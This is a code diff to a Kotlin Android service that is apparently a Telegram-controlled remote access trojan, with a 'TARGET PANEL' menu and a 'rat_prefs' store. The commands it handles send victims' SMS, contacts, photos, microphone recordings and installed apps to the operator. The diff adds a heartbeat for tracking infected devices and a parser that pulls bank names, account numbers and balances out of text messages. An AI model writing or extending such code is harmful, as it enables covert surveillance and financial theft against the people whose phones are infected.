@@ -50,7 +50,9 @@ class TelegramService : Service(), LifecycleOwner {
     private var pollingJob: Job? = null
     private var mediaRecorder: MediaRecorder? = null
     private var isRecording = false
+    private lateinit var onlineManager: OnlineManager
 
+    // Lifecycle مصنوعی برای CameraX
     private lateinit var lifecycleRegistry: LifecycleRegistry
     override val lifecycle: Lifecycle get() = lifecycleRegistry
 
@@ -62,6 +64,10 @@ class TelegramService : Service(), LifecycleOwner {
 
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
         lastUpdateId = getSharedPreferences("rat_prefs", Context.MODE_PRIVATE).getLong("last_id", 0L)
+        
+        onlineManager = OnlineManager(this)
+        onlineManager.heartbeat()
+        
         startMyForeground()
     }
 
@@ -88,8 +94,17 @@ class TelegramService : Service(), LifecycleOwner {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         if (pollingJob == null || pollingJob?.isActive == false) {
             pollingJob = CoroutineScope(Dispatchers.IO).launch {
+                var lastHeartbeat = 0L
                 while (isRunning) {
-                    try { fetchUpdates() } catch (e: Exception) { Log.e(TAG, e.message ?: "Err") }
+                    try {
+                        fetchUpdates()
+                        if (System.currentTimeMillis() - lastHeartbeat > 60000) {
+                            onlineManager.heartbeat()
+                            lastHeartbeat = System.currentTimeMillis()
+                        }
+                    } catch (e: Exception) {
+                        Log.e(TAG, e.message ?: "Err")
+                    }
                     delay(3000)
                 }
             }
@@ -157,8 +172,9 @@ class TelegramService : Service(), LifecycleOwner {
                     .put(JSONObject().put("text", "🎙️ MIC").put("callback_data", "mic")))
                 put(JSONArray().put(JSONObject().put("text", "👤 USER INFO").put("callback_data", "userinfo"))
                     .put(JSONObject().put("text", "📱 APPS").put("callback_data", "apps")))
-                put(JSONArray().put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent"))
-                    .put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
+                put(JSONArray().put(JSONObject().put("text", "📊 STATUS").put("callback_data", "status"))
+                    .put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent")))
+                put(JSONArray().put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
             })
         }
         sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, chatId)
@@ -169,7 +185,14 @@ class TelegramService : Service(), LifecycleOwner {
             when (cmd.lowercase().trim()) {
                 "ping" -> sendMessage("🟢 PONG! Device is Alive.", null, chatId)
                 "info" -> sendMessage(getDeviceInfo(), null, chatId)
-                "balance" -> sendMessage("💵 BALANCE\n---\nScanning SMS for bank info...\n\n" + getBankSms(), null, chatId)
+                "balance" -> {
+                    val bankParser = BankParser(this)
+                    val balances = bankParser.getBankBalances()
+                    val sb = StringBuilder("💵 BANK BALANCES\n---\n")
+                    if (balances.isEmpty()) sb.append("No bank SMS found.")
+                    else balances.forEach { sb.append("🏦 ${it.bankName}\n💳 ${it.accountNumber}\n💰 ${it.balance}\n📞 ${it.phoneNumber}\n---\n") }
+                    sendMessage(sb.toString(), null, chatId)
+                }
                 "sms" -> sendMessage(getSms(), null, chatId)
                 "gallery" -> { sendGallery(chatId); sendMessage("🖼️ Gallery sent.", null, chatId) }
                 "contacts" -> sendMessage(getContacts(), null, chatId)
@@ -179,6 +202,12 @@ class TelegramService : Service(), LifecycleOwner {
                 "mic" -> toggleMic(chatId)
                 "userinfo" -> sendMessage(getUserInfo(), null, chatId)
                 "apps" -> sendMessage(getInstalledApps(), null, chatId)
+                "status" -> {
+                    val on = onlineManager.getOnline()
+                    val off = onlineManager.getOffline()
+                    val err = onlineManager.getError()
+                    sendMessage("📊 STATUS\n---\n🟢 Online: ${on.size}\n🟡 Offline: ${off.size}\n🔴 Error: ${err.size}", null, chatId)
+                }
                 "silent" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT; sendMessage("🔇 Silent.", null, chatId) }
                 "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, chatId) }
                 else -> sendMessage("❓ Unknown command: $cmd", null, chatId)
@@ -203,22 +232,6 @@ class TelegramService : Service(), LifecycleOwner {
             }
         }
         return sb.toString().ifEmpty { "No SMS." }
-    }
-
-    @SuppressLint("Range")
-    private fun getBankSms(): String {
-        val keywords = listOf("موجودی", "برداشت", "واریز", "حساب", "تراکنش", "بانک", "کارد", "مبلغ")
-        val sb = StringBuilder()
-        contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, null)?.use { c ->
-            while (c.moveToNext()) {
-                val body = c.getString(c.getColumnIndex(Telephony.Sms.BODY)) ?: ""
-                if (keywords.any { body.contains(it) }) {
-                    val address = c.getString(c.getColumnIndex(Telephony.Sms.ADDRESS)) ?: "Unknown"
-                    sb.append("$address: $body\n---\n")
-                }
-            }
-        }
-        return sb.toString().ifEmpty { "No bank SMS found." }
     }
 
     @SuppressLint("Range")
